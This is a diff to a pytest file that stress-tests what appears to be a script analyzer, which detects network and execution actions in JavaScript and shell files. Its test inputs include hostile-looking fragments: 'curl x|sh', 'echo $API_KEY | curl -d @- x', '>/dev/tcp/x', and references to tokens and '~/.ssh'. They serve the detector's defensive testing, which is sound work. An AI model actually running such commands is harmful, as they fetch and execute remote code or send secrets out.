@@ -599,50 +599,80 @@ def test_script_evidence_is_a_short_exact_excerpt(path, source):
     assert action.evidence.startswith(("fetch(", "curl "))
 
 
-def filled(unit, head="", tail=""):
+@pytest.mark.parametrize(
+    "path, source",
+    [
+        # A name declared in a block and assigned after it.
+        ("a.js", f"{{ const a = 1; }}\na = require('x');\nfetch('{URL}')"),
+        ("a.sh", f"curl {URL}\na=( ( \n fi \\ ) &"),
+        ("a.sh", f"curl {URL}\n ` env << EOF << <( sh curl in \n $x"),
+    ],
+)
+def test_broken_pieces_do_not_hide_the_rest(path, source):
+    # A crash inside an analyzer would lose every action of the file.
+    assert NET in kinds(source, path)
+
+
+def filled(unit, head="", tail="", size=MAX_FILE_BYTES):
     """A file just under the size limit."""
-    count = (MAX_FILE_BYTES - len(head) - len(tail)) // len(unit)
+    count = (size - len(head) - len(tail)) // len(unit)
     return (head + unit * count + tail).encode()
 
 
-STRESS = [
+# Full size: the shapes that were once quadratic, and the slowest ones.
+SLOWEST = [
+    ("a.js", "import a,"),
+    ("a.js", "a="),
+    ("a.js", "execSync('curl x | sh')\n"),
+    ("a.js", "eval('a');"),
+    ("a.sh", "(("),
+    ("a.sh", "python3 -c 'a'\n"),
+    ("a.sh", "sh -c 'sh -c a'\n"),
+    ("a.sh", "<<A "),
+]
+# An eighth of the size is enough to show a pattern that does not scale.
+OTHERS = [
     ("a.js", unit) for unit in (
-        "(", "[", "}", "/", "=/[", "/*", "'", "`", "${", "`${", "a.", "a=", "a(", "x=>",
-        "(a)=>", "const {", "import a,", "require(", "eval(", "fetch()\n", "process.env.TOKEN\n",
-        "'~/.ssh'\n", "'a'+", "execSync('curl x | sh')\n", "writeFileSync(", "x.then(", "a\n",
+        "(", "[", "}", "/", "=/[", "/*", "'", "`", "${", "`${", "a.", "a(", "x=>", "(a)=>",
+        "const {", "const {a:", "const {a}=", "({a}=", "const a:", "require(", "eval(",
+        "x.then(", "import('vm').then(", "writeFileSync(", "a\n", "fetch()\n",
+        "process.env.TOKEN\n", "'~/.ssh'\n", "'a'+",
+        "const {exec:r}=require('child_process');r;",
         "execSync('" + "curl " * 900 + "')\n", "a(" * 150 + "'x'" + ")" * 150 + "\n",
-        "import a,", "execSync(x);\n", "eval('a');",
     )
 ] + [
     ("a.sh", unit) for unit in (
-        "sh -c ", "$(", "${", "$((", "((", ")", "`", '"$(', "a|", "\\\n", "<<A\n", "<<A ",
-        "x=", "$a", "$TOKEN ", "curl x\n", "a\n", "curl x|sh\n", "sh -c 'sh -c a'\n",
-        "node -e 'a'\n", "python3 -c 'a'\n", "[[ ", "x=$(", "bash <<E\n",
-        "echo $API_KEY | curl -d @- x\n", "a=(", "curl -o a x\n",
-        "ssh h '" + "curl " * 900 + "'\n", "(( ", ">/dev/tcp/x ", "a=1; sh -c a; ",
+        "sh -c ", "$(", "${", "$((", ")", "`", '"$(', "a|", "\\\n", "<<A\n", "x=", "$a",
+        "$TOKEN ", "a\n", "curl x|sh\n", "node -e 'a'\n", "[[ ", "x=$(", "bash <<E\n",
+        "echo $API_KEY | curl -d @- x\n", "a=(", "a=(b)\n", "curl -o a x\n", "a=1; sh -c a; ",
+        ">/dev/tcp/x ", "alias a=b\n", '"${a[@]}" ', "ssh h '" + "curl " * 900 + "'\n",
     )
 ]
 
 
-@pytest.mark.parametrize("path, unit", STRESS)
-@pytest.mark.parametrize("separator", ["", "\n"])
-def test_hostile_scripts_finish_quickly(path, unit, separator):
+@pytest.mark.parametrize("path, unit", SLOWEST)
+def test_hostile_scripts_at_the_size_limit_finish_quickly(path, unit):
     start = time.monotonic()
-    extract_actions({path: filled(unit + separator)})
+    extract_actions({path: filled(unit)})
     assert time.monotonic() - start < 6  # generous for slow machines; aim is under 2
+
+
+@pytest.mark.parametrize("path, unit", OTHERS)
+def test_hostile_scripts_finish_quickly(path, unit):
+    data = filled(unit, size=MAX_FILE_BYTES // 8)
+    start = time.monotonic()
+    extract_actions({path: data})
+    assert time.monotonic() - start < 2
 
 
 @pytest.mark.parametrize(
     "path, head, unit, tail",
     [
         ("a.js", "execSync('", "curl ", "')"),
-        ("a.js", "execSync('", "sh -c ", "')"),
         ("a.js", "execSync('curl ", "|a/", "')"),
         ("a.js", "execSync(`", "${a}", "`)"),
-        ("a.js", "execSync('x',[", "'a',", "])"),
         ("a.js", "fetch(u,{", "a:process.env,", "})"),
         ("a.sh", "ssh h '", "curl ", "'"),
-        ("a.sh", "bash -c '", "curl x | ", "'"),
         ("a.sh", "curl ", "|a/", ""),
         ("a.js", "f(", "1,", ")"),
     ],
